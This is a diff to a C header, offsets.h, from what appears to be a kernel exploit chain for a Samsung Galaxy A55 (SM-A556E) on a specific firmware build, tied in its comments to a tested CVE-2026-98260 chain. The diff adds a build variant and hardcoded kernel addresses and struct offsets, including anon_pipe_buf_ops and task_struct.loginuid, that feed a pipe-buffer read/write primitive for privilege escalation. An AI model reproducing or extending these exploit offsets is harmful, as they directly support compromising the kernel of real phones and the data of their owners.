@@ -1,8 +1,17 @@
 /*
  * offsets.h -- SM-A556E (a55x / S5E8845), firmware A556EXXUIEZJ1,
- * kernel 6.1.162-android14-11.  Diturunkan dari kernel image device-exact:
- *   reference/vmlinux.nm, reference/vmlinux-btf.raw,
- *   reference/a55x-profile.h   (arsip: CVE-2026-98260-A556EXXUIEZJ1/reference/)
+ * kernel 6.1.162-android14-11.
+ *
+ * Default values target the retail A556EXXUIEZJ1 device image (the tested
+ * CVE-2026-98260 chain).  The OSS/Kleaf build produced from
+ * reference/a556e_defconfig differs by +0x40 for a few data symbols;
+ * define A556_OSS_KERNEL (make VARIANT=oss) to use that build.
+ *
+ * References:
+ *   reference/a556e_defconfig          exact kernel .config
+ *   reference/a556e-profile.h          OSS/Kleaf VA + struct profile
+ *   reference/a556e-System.map.symbols symbol excerpt from that build
+ *
  * Semua alamat = link-time VA (KIMAGE_VA_BASE + offset); slide ditambahkan runtime.
  */
 #ifndef OFFSETS_H
@@ -114,8 +123,14 @@ struct umh_subprocess_info
 /* task_struct.loginuid @0x8F8 (BTF; proc_loginuid_read membaca [X0,#0x8F8]). */
 #define OFF_TASK_LOGINUID 0x8F8ULL
 
-/* pipe read/write primitive. pipe_inode_info.bufs @0xa8, pipe_buffer size 0x28. */
+/* pipe read/write primitive. pipe_inode_info.bufs @0xa8, pipe_buffer size 0x28.
+ * Retail A556EXXUIEZJ1 device image : ...d190 (default, tested chain).
+ * OSS/Kleaf build from our config  : ...d1d0 (A556_OSS_KERNEL). */
+#ifdef A556_OSS_KERNEL
+#define ANON_PIPE_BUF_OPS_STATIC 0xffffffc00920d1d0ULL
+#else
 #define ANON_PIPE_BUF_OPS_STATIC 0xffffffc00920d190ULL
+#endif
 #define VMEMMAP_BASE 0xfffffffe00000000ULL
 #define MEMSTART_ADDR 0x80000000ULL
 #define STRUCT_PAGE_SIZE 0x40ULL
